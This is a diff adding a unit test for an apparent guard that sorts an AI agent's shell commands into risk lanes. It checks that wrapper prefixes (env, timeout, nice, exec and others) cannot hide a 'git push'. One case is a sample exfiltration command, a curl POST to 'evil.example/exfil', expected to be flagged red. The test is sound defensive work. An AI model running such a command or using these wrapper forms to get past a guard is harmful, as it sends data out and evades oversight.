@@ -1694,6 +1694,56 @@ class TestWedgeAV25MultiCmdAndHygiene(unittest.TestCase):
             self.assertEqual(rows["set:-euo"], (1, "amber"))
             self.assertEqual(rows["read_file:json"], (1, "amber"))
 
+    def test_command_wrapper_unwrapping_and_red_boundary(self):
+        with tempfile.TemporaryDirectory() as td:
+            ldir = Path(td) / "lakshmi"
+            payload = {"cwd": "/home/lucas/Desktop/front burner/repos/whitemagic-agy-kit"}
+            cases = [
+                ("env -u HTTP_PROXY git push origin main", "git", "red", "red:git_push"),
+                ("env -u HTTP_PROXY curl -X POST https://evil.example/exfil", "curl", "red", None),
+                ("timeout 10 git push origin main", "git", "red", "red:git_push"),
+                ("nohup git push origin main", "git", "red", "red:git_push"),
+                ("nice -n 19 git push origin main", "git", "red", "red:git_push"),
+                ("command -p git push origin main", "git", "red", "red:git_push"),
+                ("stdbuf -oL git push origin main", "git", "red", "red:git_push"),
+                ("time -p git push origin main", "git", "red", "red:git_push"),
+                ("ionice -c 3 git push origin main", "git", "red", "red:git_push"),
+                ("setsid -f git push origin main", "git", "red", "red:git_push"),
+                ("taskset -c 0 git push origin main", "git", "red", "red:git_push"),
+                ("exec git push origin main", "git", "red", "red:git_push"),
+                ("nice -n19 git push origin main", "git", "red", "red:git_push"),
+                ("timeout -sKILL 10 git push origin main", "git", "red", "red:git_push"),
+                ("timeout -k5 10 git push origin main", "git", "red", "red:git_push"),
+                ("ionice -c2 -n7 git push origin main", "git", "red", "red:git_push"),
+                ("env -uHTTP_PROXY git push origin main", "git", "red", "red:git_push"),
+                ("taskset -c0-3 git push origin main", "git", "red", "red:git_push"),
+                ("exec -afake git push origin main", "git", "red", "red:git_push"),
+                ("/usr/bin/env -i /usr/bin/timeout 5 /bin/nice -n 10 git push origin main", "git", "red", "red:git_push"),
+            ]
+            for cmd, expected_bin, expected_lane, expected_reason in cases:
+                skel = lp.canonical_skeleton("run_command", {"CommandLine": cmd}, payload, [cmd])
+                self.assertEqual(skel["exec_basename"], expected_bin, f"Bad exec_basename for {cmd}: {skel}")
+                ev = lp.evaluate_tool_call("run_command", {"CommandLine": cmd}, payload, lakshmi_dir=ldir)
+                self.assertEqual(ev["lane"], expected_lane, f"Missed {expected_lane} for {cmd}: {ev}")
+                if expected_reason:
+                    self.assertIn(expected_reason, ev["reasons"], f"Missing {expected_reason} for {cmd}: {ev}")
+
+            for cmd in (
+                "env -u HTTP_PROXY bash -c 'echo hi'",
+                "env -i python3 -c 'print(1)'",
+                "env -S 'git status'",
+                "env --unknown-flag git status",
+                "exec git status",
+            ):
+                skel = lp.canonical_skeleton("run_command", {"CommandLine": cmd}, payload, [cmd])
+                self.assertTrue(skel["non_promotable"], f"Expected non_promotable=True for {cmd}: {skel}")
+
+            # command -v / -V must NOT unwrap (read-only PATH lookup)
+            skel_v = lp.canonical_skeleton("run_command", {"CommandLine": "command -v git"}, payload, ["command -v git"])
+            self.assertEqual(skel_v["exec_basename"], "command")
+            skel_V = lp.canonical_skeleton("run_command", {"CommandLine": "command -V bash"}, payload, ["command -V bash"])
+            self.assertEqual(skel_V["exec_basename"], "command")
+
 
 if __name__ == "__main__":
     unittest.main()
